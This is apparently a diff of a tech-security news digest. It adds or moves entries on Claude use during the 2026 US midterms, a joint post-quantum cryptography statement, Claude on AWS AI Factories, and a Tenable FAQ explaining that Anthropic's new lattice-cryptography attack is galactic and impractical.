+Where DevOps, platform, and site reliability engineering teams found the most time savings
+
+Why long-deferred migrations were now in reach, with code modernization and migration initiatives happening over 50 percent faster on average
+
+Where human judgment still matters most, including product direction, prioritization, and compliance
+
+The organizations in the IDC study gave Claude Code more of the routine SDLC work and kept product direction, prioritization, compliance decisions, and other critical work with their employees. This study was written for technology, engineering, and finance leaders deciding where agentic coding fits in their organization and what to measure as they adopt it.
+
+Check out the full report, here (opens in new tab), and a report snapshot, here. (opens in new tab)
+
+We hope you find this study useful as a reference point for your own evaluations, and test these assumptions against your own numbers via the Claude Code analytics dashboard and its Value tab (opens in new tab), contribution metrics (opens in new tab) (in beta), and, for eligible Claude Enterprise customers, smart reports (opens in new tab).
+
+Get started with Claude Code for Enterprise (opens in new tab) today.
+
+### [Looking back on the 2026 midterms](https://www.anthropic.com/research/2026-midterms)
+2026-12-03 · Anthropic Research
+
+> During the midterms, we also found that our safeguards pointed people to reliable sources of voting information, and that election-related misuse was extremely rare
+
+More people used Claude during the 2026 US midterms than during any previous US election. On Election Day, about 10% of US Claude.ai conversations touched on politics, broadly defined, and more than 5% were specifically about elections or voting. In this post, we look at what people asked and how that changed as Election Day approached.
+
+Most people came to Claude for information, such as how to register to vote or where candidates stood on an issue, rather than asking it to make a choice for them. But in lower-profile contests, such as judicial races and ballot measures, people were much more likely to ask Claude to help them weigh their options or decide whom or what to vote for. Looking at these patterns can help Anthropic and the broader industry understand how people turn to AI during an election, and how we can best help them reach their own conclusions.
+
+Earlier this year, we wrote about our election safeguards and how we were preparing for the 2026 midterms. During the midterms, we also found that our safeguards pointed people to reliable sources of voting information, and that election-related misuse was extremely rare.
+
+How people used Claude during the midterms
+
+To understand how people used Claude during the midterm elections, we used Anthropic Insights, a privacy-preserving analysis method, to study random samples of US Claude.ai consumer conversations—about 1 million per week from October 12 to November 8, and 125,000 per day from October 31 to November 6. Because one person can have many conversations with Claude, our conversation samples can’t tell us how many different people had political conversations. To estimate this, we also used a separate random sample of about 250,000 US Claude.ai consumer accounts active between October 29 and November 5. The sample included up to 40 chats from each account.1 Claude classified these conversations and we looked only at aggregated results, never at the conversations themselves.
+
+We analyzed conversations at three levels. Political conversations were defined as those that touched on politics, government, public policy, or social issues. Election conversations were the subset of those conversations that addressed something specific to elections, such as voting or how elections are run. Voting conversations were those that involved requests for help with voting, such as where, when, and how to vote, or weighing the options on whom or what to vote for.
+
+Political conversations peaked on Election Day
+
+In the week before the midterm elections, about 5.9% of US consumer Claude.ai conversations touched on politics. Over the same time period, about 1.4% of conversations concerned elections, up from about 0.8% two weeks earlier. On Election Day, the share of political conversations rose to about 9.6%, and the share of election-specific conversations rose to about 5.3%. By November 6, these shares returned to roughly their October 31 levels.
+
+We also looked at how many people had these conversations. Of people in the US who used Claude.ai between October 29 and November 5, about 21% had at least one conversation that touched on politics, about 10% had at least one related to elections, and about 3.4% asked for help with voting.
+
+Most election conversations sought information
+
+During the week of the election, about 70% of election conversations came from people looking for information, such as what the results meant, how specific races turned out, or which party would control Congress, rather than, for example, asking Claude to write or analyze election-related material.
+
+Most requests for help with voting sought information or a comparison of options. About 4 in 5 of those conversations asked for facts, such as how to register or whether the user needed an ID to vote, or for a side-by-side look at their options, such as where candidates stood on an issue or what was on the ballot in the user’s area.
+
+People were more likely to ask Claude for help weighing their options, such as comparing the choices on their ballot or asking Claude which to pick, when discussing lower-profile contests, which tend to get less media attention. From October 31 through Election Day, this occurred in about 11% of conversations about Senate races, but in about 52% of conversations about ballot measures, 53% of conversations about local offices, and 73% of conversations about judicial contests.
+
+Very few people asked Claude to make a decision for them. Requests about whom or what to vote for rose from about 0.05% of conversations in the week before the election to about 0.2% on Election Day. These requests were more common in conversations about lower-profile contests.
+
+We designed Claude to help people reach their own conclusions. By default, Claude’s constitution asks it to offer balanced information on contested questions and not to volunteer its own opinions on hot-button issues. We continue to refine how Claude responds to these requests.
+
+During the week of the election, the share of conversations about elections rose compared to the previous week in every state where we had reliable location data and a large enough sample to measure the change. In Washington, DC, about 5.9% of conversations that week were about elections or voting, the highest share of any location with sufficient data, compared with about 3.5% of all US conversations with reliable location data.
+
+Our safeguards pointed people to reliable sources, and misuse remained rare
+
+As we’ve described in earlier posts, there are several ways we help people get reliable information about elections in their conversations with Claude. Our efforts during the 2026 midterms drew on previous partnerships and safeguards we implemented for the 2024 US presidential election. From March 2026 until after the midterms, when a user asked Claude about registration, polling places, or election dates, a banner linked them to TurboVote, a nonpartisan resource from Democracy Works. From October until after the midterms, Claude also shared reliable, state-specific voting details from Democracy Works in its conversations, such as where to vote and what ID requirements applied. And on election night and in the days after, Claude showed live results from the Associated Press.
+
+About 0.002% of all conversations we analyzed in the week before the election were flagged as violations of our election integrity policies. This reflects what people tried to do, not whether they succeeded, and includes attempts Claude refused.
+
+Throughout this cycle, our safety teams also detected and disrupted election-related abuse quickly. We banned hundreds of accounts for attempted policy violations related to the US midterms. This abuse largely fell into one of the following four categories. In most cases, these activities appeared to have limited reach:
+
+Fake local news sites: Bad actors used Claude to write articles for websites that were presented as independent outlets, but were in fact run for campaigns or paying clients.
+
+Content for ad revenue: Claude was used to write fabricated news stories and video scripts, including false claims about voting and election results. These were then published on monetized social media channels and websites.
+
+Inauthentic social media accounts: Claude was asked to invent social media personas and generate posts for these fake accounts, with the aim of simulating grassroots support and influencing political discourse.
+
+Undisclosed paid promotion: Claude was used to write scripts for campaigns in which real people (such as streamers and influencers) were paid to deliver political messages without disclosing who was behind them.
+
+Around Election Day, we had a dedicated team who monitored for misuse and were ready to respond to election-related incidents. They also worked with others in the industry to detect and act on activity that spanned multiple platforms.
+
+Looking ahead
+
+The 2026 midterms gave us our clearest look yet at how people use Claude during elections. These findings suggest that AI is an increasingly important tool for people seeking election information. People turned to Claude to navigate the voting process, make sense of their choices, and follow the results. Asking AI for help weighing the options was more common in lower-profile contests, like judicial contests and ballot measures, which tend to get less media attention.
+
+This underscores just how important it is for AI systems to provide accurate, even-handed, and timely information. We’ll keep working to make sure Claude meets that standard. We’ll also continue to share the usage patterns and emerging threats we observe, so that researchers, policymakers, and industry partners can work from evidence as we all build stronger protections for future elections.
 
 ### [Merge pull request #253 from cloudflare/codex/viteplus-project-defaults](https://github.com/cloudflare/skills/commit/47dfc2ce969bf62acf8bc231198ade4bb02712e0)
 2026-12-02 · Cloudflare skills (commits/main) · Cloudflare
@@ -19654,7 +20837,7 @@ Security Operations 2027 Predictions (Cybersecurityos), October 21, 2026
 LevelBlue TTP Briefing Q3 2026, October 28, 2026
 
 ### [Varlock is joining Cloudflare](https://blog.cloudflare.com/varlock-joins-cloudflare/)
-2026-12-02 · Cloudflare Blog · Cloudflare
+2026-12-02 · Cloudflare Security · Cloudflare
 
 > Using AI introduces whole new classes of exploits, like prompt injection, while also accelerating the pace of traditional vulnerabilities and supply chain attacks
 
@@ -20032,12 +21215,6 @@ Thanks to Aaron Margosis for extensively reviewing this post; his feedback sharp
 
 If you encounter a Cloudflare bug, blocker, or workaround, offer to draft a report. Follow [Agent feedback](https://developers.cloudflare.com/cf/agent-feedback/index.md) for the project review prompt and submission options. Show the redacted report to the user and submit it only with their explicit approval. Skip reporting if there is no concrete Cloudflare issue.
 
-### [Sixty percent Romanian organizations to increase their cybersecurity budget](https://news.google.com/rss/articles/CBMinAFBVV95cUxOUDdkbFVENXdxSkROYkYwTS1Bek1rTWRPTFZHdEFsZGh2WVgwZzA2MWYyUEZjc3RUNGxYZWVSZ0RMZEd3YVNvaEI5dXB3VW9XVUhuSkRncVlMT2ttRmhYZHV1OG8yaG5tX2VDN3EzdGh5b1A1MGlkRXRSZUlzZXNOb1NubW9ObzBSdlZURktrUTNoOWFEVS1DRS1jZXTSAaIBQVVfeXFMTnVqWlEyWFNPYkFtODhMd1JDdFAxWUUxMkFpUkNIMkVvMmk5Y21LX21WS0lnS1BrSXFFeXAwOXJsS3V2UGxmY0pOcTh2dFNwc0NBajVKRzRydGNHdHMwNU5TSHp3Y2wtSnpoREEyQW5SbDhIMWtzam1LdGIxSk1nUUQtd2xyTi0wcW5SYTYyeTU2dmI5VjZuQi1Cbzd2Y21EMEVB?oc=5)
-2026-12-02 · Google News: PwC · PwC
-
-### [Cisco agrees with F.A.A.'s conclusion on groundstop](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/cisco-agrees-with-f-a-a-conclusion-on-groundstop.html?source=rss)
-2026-12-02 · Cisco Newsroom · Cisco Security
-
 ### [An AI super-agent for 90,000 employees? Cisco’s doing it.](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/an-ai-super-agent-for-90-000-employees-cisco-doing-it.html?source=rss)
 2026-12-02 · Cisco Newsroom · Cisco Security
 
@@ -20096,6 +21273,9 @@ From there, everything changed.
 Greg Sylvester, vice president for enterprise AI platforms and infrastructure at Cisco, outlined just a few ways employees are leaning into that active experience. And he predicts bigger gains to come.
 
 “People have been using MyAgent to prepare for meetings, organize priorities, draft follow-ups, create content, as well as repeat common workflows. These are practical productivity gains, but they also point to something bigger: a whole new way of working. Once employees give MyAgent context and teach it how they work, it supports them in all new ways.”
+
+### [Cisco agrees with F.A.A.'s conclusion on groundstop](https://newsroom.cisco.com/c/r/newsroom/en/us/a/y2026/m12/cisco-agrees-with-f-a-a-conclusion-on-groundstop.html?source=rss)
+2026-12-02 · Cisco Newsroom · Cisco Security
 
 ### [Meta Account: what it is, and how to unlink your accounts | Kaspersky official blog](https://www.kaspersky.com/blog/what-is-meta-account/58658/)
 2026-12-02 · Kaspersky Blog · Kaspersky
@@ -20405,9 +21585,6 @@ Boards should also ask “what needs to change now” with their cryptographic i
 
 “One thing has come into clearer focus: we must do the hard work while we still have time,” he concluded.
 
-### [PwC, Armadin partner to integrate agentic AI offensive security into cybersecurity consulting and managed services](https://news.google.com/rss/articles/CBMi3wFBVV95cUxQMnVDb2VqVWRueUFvdzgzUTlmaWRVS0NCZ2Z1V1ViZXhFMUYtYUx2Z3ZTVWxDQWxhTXNndHJ2NDJuMVZrMTVrdFQ1VHdyZGJ3RC0xUy1GVG1zMHEtRjJiSHZ2aEFZRU1RLVpQZ0xoNTJ5N1lfdGZoZjQyYmt5UmtPYzR0TldmWTE5MjkwbHByNWo4c3VUb3NoYnl3N2ZIcnRSSUFQYlNtNXhRcEtNRWJuYXI1X3NMLTFHZEVlMnowWjZBUzdBODZVb29wcFczdTZnXzhWUUljZlZJV1R6YWQ4?oc=5)
-2026-12-02 · Google News: PwC · PwC
-
 ### [What sandbox-breaking AI swarms reveal about tomorrow's cyber threats](https://www.buzzsprout.com/2018149/20201096)
 2026-12-02 · Talos Takes · Bitdefender
 
@@ -20601,6 +21778,79 @@ We strongly support the guidance issued⁠(opens in a new window) by the U.S. go
 ### [AI security is India's biggest cyber preparedness gap, finds PwC survey](https://news.google.com/rss/articles/CBMipAFBVV95cUxOcndDUHdSUlNEOTdtMUZKMlhRVmpJUlVJMGNKR0EwZUgzREVIQ1NvTVM3R2FRT1ZYTDJsZ3JPaWhIQ3pueV9GbWE1QnR0dnQtd2VFd2VHMXpsbWl5Mno5b3ZyMERMdUtZeDZZU2h6NVllVnRmMzgzOF9zVWhtNnoyYTJfY1ZCX2thU3NmUXNYQ1liN29jdTZnbld1WDlscUFNcTJSedIBqgFBVV95cUxNMnA4anQ1S3R4QXB1MjJOZk0wUHVGUnpOSm5TbDJTc0FBVGR5dFFja3BWM1ROVmxsZThWZkw3WXVHVUxScnpJeHdjWmM5S1FHRlpfa1pjQkNkdEFoMFMyUndNNXNpdnpQakF6WGNfbmJuMHBwNXZVeVIwaUtReDVHNVU3TlY1dGh1XzY1M2FlUEx1XzhSLVdQb2VRaUZWY1UxejBkbUE3SXdRQQ?oc=5)
 2026-12-02 · Google News: PwC · PwC
 
+### [Joint statement on transition to post-quantum cryptography](https://www.anthropic.com/news/joint-statement-post-quantum-cryptography)
+2026-12-02 · Anthropic News
+
+> A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle: We strongly support the guidance issued by the U
+
+A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle:
+
+We strongly support the guidance issued by the U.S. government urging organizations to move to the algorithms in the National Institute of Standards and Technology (NIST) Post-Quantum Cryptography (PQC) standards and to accelerate the migration as soon as possible. We are working to support organizations and governments in implementing this change across the internet.
+
+### [Run Claude on premises via AWS AI Factories](https://claude.com/resources/articles/run-claude-on-premises-via-AWS-AI-factories)
+2026-12-02 · Claude Blog · Anthropic
+
+> New models will be available in your AI Factory when they launch in AWS Regions, with the same Bedrock capabilities and APIs
+
+Claude via AWS AI Factories is now available, allowing enterprises to run Claude in their own data center, on a dedicated deployment that AWS builds and operates.* With AWS AI Factories, customers provide the data center space, power, and cooling, and AWS holds the deployment to the same security and operational standards as any AWS Region. Claude is served through Amazon Bedrock inside the AWS AI Factory, with inference running entirely on AI infrastructure in the customer's own data center, so inputs and outputs stay on premises.
+
+Built for regulated and sovereign workloads
+
+Customers across industries want to run the most capable AI models in their own data centers. Some need dedicated compute, while others are working in a highly regulated industry or under strict data sovereignty laws that require keeping data on premises. Chip makers protecting sensitive IP, trading firms running a proprietary strategy, and national agencies that need sovereign infrastructure for cyber defense could all benefit from running Claude on critical workloads. But standing up the required AI infrastructure requires specialized expertise, years of effort, and adds ongoing operational complexity.
+
+Claude via AWS AI Factories removes these barriers, so you can:
+
+Access Claude's latest models: Build agents and applications with Claude Opus, Claude Sonnet, and Claude Haiku models. Access to Claude Fable models will vary by geography. New models will be available in your AI Factory when they launch in AWS Regions, with the same Bedrock capabilities and APIs.
+
+Keep sensitive data on premises: Inference runs entirely on infrastructure in your data center, with prompts and outputs staying in your own environment. Anthropic’s Enterprise Frontier Safeguards (in public beta) will be available.
+
+Let AWS handle the infrastructure: AWS deploys and operates your data center, and you and AWS jointly agree on operator nationality and security clearance. Once live, your AI Factory connects to the AWS services, tools, and data pipelines you already use.
+
+### [New ways to build with Claude on AWS](https://claude.com/resources/articles/new-ways-to-build-with-claude-on-aws)
+2026-12-02 · Claude Blog · Anthropic
+
+> New: Claude via AWS AI Factories Regulation and sovereignty rules require some organizations to keep their most sensitive data in their own data centers, where Claude hasn't...
+
+This week at re:Invent, we’re announcing two new ways to build with Claude on AWS: Claude Managed Agents for Amazon Bedrock and Claude via AWS AI Factories.
+
+Claude Managed Agents for Amazon Bedrock (opens in new tab) lets teams build and run agents that can work for hours at a time, with AWS operating the service and processing the data.
+
+Claude via AWS AI Factories (opens in new tab) brings Claude models into a customer’s own data center, on infrastructure that AWS deploys and operates.
+
+New: Claude Managed Agents for Amazon Bedrock
+
+Running an agent for hours usually means building an environment to run it and a way to save its progress. With Claude Managed Agents for Amazon Bedrock, now in public preview, AWS operates the service that handles both. Teams can build with Claude Managed Agents under the AWS governance controls they already use, including IAM to manage agent access and CloudTrail to log activity.
+
+Claude Managed Agents is ideal for long-running complex work that spans many systems. A manufacturer, for example, could build an agent to move a decades-old system to a modern language while its engineers review the changes. A financial services firm could use an agent to test controls ahead of an audit and report what needs fixing. Software companies could build agents into their own products for their customers, like a project management tool where an agent drafts a campaign brief based on a project’s tasks and files, and then returns it for review.
+
+New: Claude via AWS AI Factories
+
+Regulation and sovereignty rules require some organizations to keep their most sensitive data in their own data centers, where Claude hasn't been available until now. With Claude via AWS AI Factories, AWS and Anthropic are bringing Claude models on premises for the first time.
+
+Customers will have access to Claude Opus, Claude Sonnet, and Claude Haiku models. Access to Claude Fable will vary by geography. With AWS AI Factories, inference runs entirely in the customer’s own data center, so prompts and outputs stay on premises by default.
+
+For example, a bank operating in a country where regulations require account records to remain in its own data centers could work with Claude for critical work, like fraud prevention or anti-money laundering investigations that need to correlate sensitive financial activity across millions of transactions.
+
+Enterprise Frontier Safeguards for AWS customers
+
+As customers decide how to build with Claude on AWS, many in regulated industries like financial services and healthcare need to prevent misuse of AI, without giving up control over where their data is stored or who has access to it. Enterprise Frontier Safeguards (EFS), developed with more than 100 customers and with cloud partners including AWS, provides state-of-the-art detection of sophisticated misuse while remaining compatible with zero data retention (ZDR). With EFS, automated safety monitoring analyzes data stored directly on infrastructure controlled by the customer.
+
+EFS is in public beta for eligible customers and will also be available in AWS AI Factories. On Amazon Bedrock, AWS operates the safeguards. Once the customer connects its own Amazon S3 bucket, prompts and responses stay within the AWS boundary, in storage the customer controls, and findings go to the customer’s own team. Neither Anthropic nor AWS retains the customer’s data. EFS doesn't currently cover Claude Managed Agents sessions.
+
+Other ways to build with Claude and AWS
+
+Many companies choose based on who will work with Claude, whether that’s developers building products or employees doing everyday work. They also consider whether they want AWS or Anthropic to operate the service. Customers can combine options as their needs change.
+
+Claude on Amazon Bedrock: Developers build with Claude models through AWS’s own service. This option suits customers that want AWS as their data processor or inference kept in a supported geography, and it includes select models in AWS GovCloud (US).
+
+Claude Platform on AWS: Developers can access the full Claude Platform, operated by Anthropic. New features and betas typically arrive the same day as on the native Claude Platform.
+
+Claude Enterprise in AWS Marketplace: Companies can give employees Chat, Claude Cowork, and Claude Code in a single seat, with enterprise admin controls.
+
+Claude Desktop on Amazon Bedrock: Employees work in the Claude desktop app, including Chat, Claude Cowork, and Claude Code, with requests running through Amazon Bedrock in the company’s own AWS account.
+
+To get started, contact your AWS or Anthropic account team.
+
 ### [Wellbeing and AI use: A study of 2,000 Claude users](https://www.anthropic.com/research/wellbeing-ai-use)
 2026-12-02 · Anthropic Research · Anthropic
 
@@ -20746,79 +21996,6 @@ Learning from people outside Anthropic: In September, we convened a group of out
 
 Opening up the data: We’re piloting a researcher access program to give external researchers privacy-protective access to Claude usage data for their own independent studies so that we can enable more studies on how AI is used, and how it affects people’s lives.
 
-### [Joint statement on transition to post-quantum cryptography](https://www.anthropic.com/news/joint-statement-post-quantum-cryptography)
-2026-12-02 · Anthropic News
-
-> A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle: We strongly support the guidance issued by the U
-
-A joint statement from Amazon, Anthropic, Apple, Cloudflare, Google, Microsoft, OpenAI, and Oracle:
-
-We strongly support the guidance issued by the U.S. government urging organizations to move to the algorithms in the National Institute of Standards and Technology (NIST) Post-Quantum Cryptography (PQC) standards and to accelerate the migration as soon as possible. We are working to support organizations and governments in implementing this change across the internet.
-
-### [Run Claude on premises via AWS AI Factories](https://claude.com/resources/articles/run-claude-on-premises-via-AWS-AI-factories)
-2026-12-02 · Claude Blog · Anthropic
-
-> New models will be available in your AI Factory when they launch in AWS Regions, with the same Bedrock capabilities and APIs
-
-Claude via AWS AI Factories is now available, allowing enterprises to run Claude in their own data center, on a dedicated deployment that AWS builds and operates.* With AWS AI Factories, customers provide the data center space, power, and cooling, and AWS holds the deployment to the same security and operational standards as any AWS Region. Claude is served through Amazon Bedrock inside the AWS AI Factory, with inference running entirely on AI infrastructure in the customer's own data center, so inputs and outputs stay on premises.
-
-Built for regulated and sovereign workloads
-
-Customers across industries want to run the most capable AI models in their own data centers. Some need dedicated compute, while others are working in a highly regulated industry or under strict data sovereignty laws that require keeping data on premises. Chip makers protecting sensitive IP, trading firms running a proprietary strategy, and national agencies that need sovereign infrastructure for cyber defense could all benefit from running Claude on critical workloads. But standing up the required AI infrastructure requires specialized expertise, years of effort, and adds ongoing operational complexity.
-
-Claude via AWS AI Factories removes these barriers, so you can:
-
-Access Claude's latest models: Build agents and applications with Claude Opus, Claude Sonnet, and Claude Haiku models. Access to Claude Fable models will vary by geography. New models will be available in your AI Factory when they launch in AWS Regions, with the same Bedrock capabilities and APIs.
-
-Keep sensitive data on premises: Inference runs entirely on infrastructure in your data center, with prompts and outputs staying in your own environment. Anthropic’s Enterprise Frontier Safeguards (in public beta) will be available.
-
-Let AWS handle the infrastructure: AWS deploys and operates your data center, and you and AWS jointly agree on operator nationality and security clearance. Once live, your AI Factory connects to the AWS services, tools, and data pipelines you already use.
-
-### [New ways to build with Claude on AWS](https://claude.com/resources/articles/new-ways-to-build-with-claude-on-aws)
-2026-12-02 · Claude Blog · Anthropic
-
-> New: Claude via AWS AI Factories Regulation and sovereignty rules require some organizations to keep their most sensitive data in their own data centers, where Claude hasn't...
-
-This week at re:Invent, we’re announcing two new ways to build with Claude on AWS: Claude Managed Agents for Amazon Bedrock and Claude via AWS AI Factories.
-
-Claude Managed Agents for Amazon Bedrock (opens in new tab) lets teams build and run agents that can work for hours at a time, with AWS operating the service and processing the data.
-
-Claude via AWS AI Factories (opens in new tab) brings Claude models into a customer’s own data center, on infrastructure that AWS deploys and operates.
-
-New: Claude Managed Agents for Amazon Bedrock
-
-Running an agent for hours usually means building an environment to run it and a way to save its progress. With Claude Managed Agents for Amazon Bedrock, now in public preview, AWS operates the service that handles both. Teams can build with Claude Managed Agents under the AWS governance controls they already use, including IAM to manage agent access and CloudTrail to log activity.
-
-Claude Managed Agents is ideal for long-running complex work that spans many systems. A manufacturer, for example, could build an agent to move a decades-old system to a modern language while its engineers review the changes. A financial services firm could use an agent to test controls ahead of an audit and report what needs fixing. Software companies could build agents into their own products for their customers, like a project management tool where an agent drafts a campaign brief based on a project’s tasks and files, and then returns it for review.
-
-New: Claude via AWS AI Factories
-
-Regulation and sovereignty rules require some organizations to keep their most sensitive data in their own data centers, where Claude hasn't been available until now. With Claude via AWS AI Factories, AWS and Anthropic are bringing Claude models on premises for the first time.
-
-Customers will have access to Claude Opus, Claude Sonnet, and Claude Haiku models. Access to Claude Fable will vary by geography. With AWS AI Factories, inference runs entirely in the customer’s own data center, so prompts and outputs stay on premises by default.
-
-For example, a bank operating in a country where regulations require account records to remain in its own data centers could work with Claude for critical work, like fraud prevention or anti-money laundering investigations that need to correlate sensitive financial activity across millions of transactions.
-
-Enterprise Frontier Safeguards for AWS customers
-
-As customers decide how to build with Claude on AWS, many in regulated industries like financial services and healthcare need to prevent misuse of AI, without giving up control over where their data is stored or who has access to it. Enterprise Frontier Safeguards (EFS), developed with more than 100 customers and with cloud partners including AWS, provides state-of-the-art detection of sophisticated misuse while remaining compatible with zero data retention (ZDR). With EFS, automated safety monitoring analyzes data stored directly on infrastructure controlled by the customer.
-
-EFS is in public beta for eligible customers and will also be available in AWS AI Factories. On Amazon Bedrock, AWS operates the safeguards. Once the customer connects its own Amazon S3 bucket, prompts and responses stay within the AWS boundary, in storage the customer controls, and findings go to the customer’s own team. Neither Anthropic nor AWS retains the customer’s data. EFS doesn't currently cover Claude Managed Agents sessions.
-
-Other ways to build with Claude and AWS
-
-Many companies choose based on who will work with Claude, whether that’s developers building products or employees doing everyday work. They also consider whether they want AWS or Anthropic to operate the service. Customers can combine options as their needs change.
-
-Claude on Amazon Bedrock: Developers build with Claude models through AWS’s own service. This option suits customers that want AWS as their data processor or inference kept in a supported geography, and it includes select models in AWS GovCloud (US).
-
-Claude Platform on AWS: Developers can access the full Claude Platform, operated by Anthropic. New features and betas typically arrive the same day as on the native Claude Platform.
-
-Claude Enterprise in AWS Marketplace: Companies can give employees Chat, Claude Cowork, and Claude Code in a single seat, with enterprise admin controls.
-
-Claude Desktop on Amazon Bedrock: Employees work in the Claude desktop app, including Chat, Claude Cowork, and Claude Code, with requests running through Amazon Bedrock in the company’s own AWS account.
-
-To get started, contact your AWS or Anthropic account team.
-
 ### [Bringing dots to more people in ChatGPT](https://openai.com/index/bringing-dots-to-more-people-in-chatgpt)
 2026-12-02 · OpenAI Blog
 
@@ -20849,157 +22026,6 @@ With the AI Action agent, an engineer simply states a goal. The agent then deter
 > Reviewing designs and potential threats as systems take shape allows engineering teams to address risks while they build
 
 GoDaddy engineers are producing code and releasing products at a pace that security teams cannot match through manual effort alone. In response, the company is using AI to assess security from the earliest stages of product development. Reviewing designs and potential threats as systems take shape allows engineering teams to address risks while they build. For GoDaddy, the goal is to sustain delivery speed without allowing security risks to grow alongside it.
-
-### [Anthropic's lattice cryptography papers: Frequently asked questions about what they mean for post-quantum security](https://www.tenable.com/blog/anthropics-lattice-cryptography-papers-what-they-mean-for-post-quantum-security)
-2026-12-01 · Tenable Blog · Anthropic
-
-> The new quantum algorithm is "galactic": faster than known attacks only for key sizes far larger than any in use
-
-Anthropic has published four theoretical papers on lattice cryptography, the math behind the new post-quantum standards ML-KEM and ML-DSA. The headline result is real, but it has no practical effect on today's security. Here's what was found, what it doesn't mean, and what to keep doing.
-
-Key takeaways
-
-There is no practical impact. The new quantum algorithm is "galactic": faster than known attacks only for key sizes far larger than any in use. For ML-KEM and ML-DSA as deployed, it is dramatically slower than existing attacks.
-
-Keep migrating to post-quantum cryptography. The real, unchanged risk is that a future quantum computer breaks RSA and elliptic-curve cryptography. ML-KEM and ML-DSA remain among the strongest options available.
-
-Make crypto agility the priority. Anthropic and the independent cryptographers who reviewed the work agree: use hybrid setups, and design systems so any one algorithm can be replaced quickly. Knowing where each algorithm runs is the first step, and Tenable can show you that today.
-
-Background
-
-On November 30, 2026, Anthropic announced and published four papers on lattice-based cryptography, a branch of post-quantum cryptography, with a verifiable code representation of their results. Anthropic says the results were found using unreleased Claude models, and that it shared them in draft with a group of outside cryptographers and the US government before release. That group, the Cryptography Incident Review Group, received the results on November 16 and published an initial assessment the same day as the papers.
-
-The results had been rumored for days, including false claims that RSA had been broken. Cryptographer Nadim Kobeissi had confirmed a significant result existed and that it did not concern RSA, and an alleged paper title circulated. The published title of the main paper is "Galactic quasi-polynomial quantum algorithms for integral and module lattices."
-
-Frequently asked questions
-
-What did Anthropic find?
-
-Anthropic found a new quantum algorithm for attacking lattice cryptography, including the math problem behind ML-KEM and ML-DSA. In theory, it's faster than the best previously known attacks. In practice, it gets faster only once keys are far larger than any in real use.
-
-The paper says so itself: "The algorithms are galactic: the bounds on their running times are asymptotic, and the algorithms are not practical for the parameter sets of ML-KEM and ML-DSA." In one example from the paper, a single step of the algorithm on a lattice of rank 1,024 prepares about 2^840 copies of a quantum state. For comparison, the observable universe has roughly 2^266 atoms.
-
-At the key sizes actually in use, the new attack is slower than the existing ones, and those existing attacks are already far beyond practical reach.
-
-There's another reason the speedup misses the real standards. ML-KEM and ML-DSA build their lattices from blocks of a fixed size (256). To get stronger, they stack more of those blocks rather than making each block bigger. The new algorithm's advantage grows as the blocks get bigger, so it doesn't gain on the standards as they're designed.
-
-Anthropic also published three more papers, which prove new connections between different lattice problems. Anthropic says these make it more confident in the security of "unstructured" lattices, a simpler kind of lattice that schemes such as FrodoKEM use.
-
-What are post-quantum cryptography (PQC), lattice-based cryptography, and Lean formalization?
-
-Post-quantum cryptography (PQC) deals with cryptographic algorithms thought to be resistant to quantum computing. Lattice-based cryptography is a form of PQC which uses enormous multi-dimensional grids of dots (lattices) instead of prime-number math used by traditional cryptography. Lean is a programming language used for writing mathematical proofs that can be checked by a computer. It is currently favored by AI for mathematics research.
-
-Which algorithms does the research cover?
-
-The research studies ML-KEM and ML-DSA, the main new post-quantum standards, and finds no practical impact on either. It doesn't affect algorithms built on other kinds of math, and it doesn't change the real risk: a future quantum computer breaking RSA and elliptic-curve cryptography.
-
-What is ML-KEM, and why was this news?
-
-ML-KEM (FIPS 203) is the NIST standard for agreeing on a secret key in a way designed to resist quantum computers. Its signature counterpart is ML-DSA (FIPS 204). Both get their security from lattices: grids of points in hundreds of dimensions, where recovering a key means finding a nearby grid point through added noise. To keep keys small and fast, both build their lattices from structured polynomials, and that structure is what the new paper studies.
-
-ML-KEM is already the default post-quantum key exchange in major browsers, content delivery networks and OpenSSH, usually as a hybrid such as X25519MLKEM768. Any credible attack on it would matter, which is why the rumors drew so much attention.
-
-Is my data at risk?
-
-Not from this research. Anthropic states that "the results do not have practical, real-world consequences for today's security systems," and that it tested whether the algorithm could be extended into a practical threat to widely deployed schemes. It could not. The review group, which estimated the attack's cost with AI help, writes that against ML-KEM and ML-DSA the new algorithm "requires vastly more computation than the best previously known attacks. Those earlier attacks are already far beyond practical reach, and the scale of the new attack is galactic." Even 2^1,000 quantum operations, it adds, "would be far below its cost for the smallest parameter sets (ML-KEM-512 and ML-DSA-44), even under assumptions favorable to the attacker."
-
-"the results do not have practical, real-world consequences for today's security systems,"
-
-The risk that does exist today is the one that drove post-quantum migration in the first place. A large quantum computer running Shor's algorithm will break RSA, Diffie-Hellman, and elliptic-curve cryptography. Attackers can record encrypted traffic now and decrypt it later. Cryptographer Michele Mosca put the timing as an inequality: if the time your data must stay secret plus the time your migration takes exceeds the time until such a computer exists, you are already behind. That calculation is unchanged by this paper.
-
-Does this change what I should do about ML-KEM?
-
-No. Anthropic says it still believes ML-KEM and ML-DSA "are two of the strongest public key algorithms available," and there is no need to change parameters or remove them.
-
-It does add a long-term consideration. Anthropic describes the results as lowering its "long-term confidence in structured lattices" and as "a limited signal that weaknesses in structured lattices could be found in the future." The review group adds an honest caveat: "It is reasonable to expect that the attack will be improved in the near future. A key question is whether such improvements will actually reduce the cost of breaking the NIST standards or other practical structured-lattice systems."
-
-That is why both Anthropic and the review group recommend the same hedges. The review group's recommendations are to:
-
-continue the transition, because "delaying the transition would prolong reliance on existing systems that can be broken with far fewer quantum resources than this new attack requires"
-
-"choose the highest security level each application can support"
-
-use "hybrids that combine schemes based on different mathematical foundations"
-
-design "agile systems so that individual schemes can be replaced quickly if the need arises"
-
-It also asks NIST and other standards bodies to prioritize additional public-key systems "based on diverse designs, even at some cost in efficiency."
-
-Why is crypto agility the main recommendation?
-
-Because no one can promise that any single algorithm will hold forever. NIST defines crypto agility as "the capabilities needed to replace and adapt cryptographic algorithms in protocols, applications, software, hardware, firmware, and infrastructures while preserving security and ongoing operations." Its guidance on crypto agility anticipates exactly this kind of news: "In the worst case, a breakthrough cryptanalytic technique can indicate the need for an immediate algorithm transition. Crypto agility is needed to smoothly implement such a transition."
-
